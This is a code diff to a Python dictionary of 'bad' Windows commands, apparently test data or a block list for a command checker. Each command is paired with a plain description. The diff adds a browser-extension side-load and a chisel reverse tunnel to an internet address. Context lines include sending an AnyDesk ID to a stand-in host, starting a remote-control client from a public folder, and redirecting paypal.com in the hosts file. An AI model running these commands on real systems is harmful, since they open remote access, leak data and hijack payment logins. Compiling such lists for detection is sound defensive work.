@@ -90,6 +90,10 @@ BAD = {
         '$id = & "C:\\ProgramData\\AnyDesk\\AnyDesk.exe" --get-id; Invoke-Rest~~Method -Method Post -Uri https://a.example.invalid/x -Body $id',
     'starts a remote control program out of a folder that any program can write to':
         'copy client~~32.ini C:\\Users\\Public\\s\\client~~32.ini; C:\\Users\\Public\\s\\client~~32.exe',
+    'loads an extension into the browser out of a folder that any program can write to':
+        'start chrome.exe --load-ext~~ension="%APPDATA%\\ext"',
+    'opens a tunnel into this PC for a computer on the internet':
+        'chis~~el.exe client 203.0.113.7:8080 R:socks',
     'sends a payment or sign-in site to a computer of a stranger':
         'Add-Content "$env:windir\\System32\\drivers\\etc\\ho~~sts" "8.8.4.4 www.paypal.com"',
     'makes encrypted connections readable for others (own root certificate, rerouted traffic)':
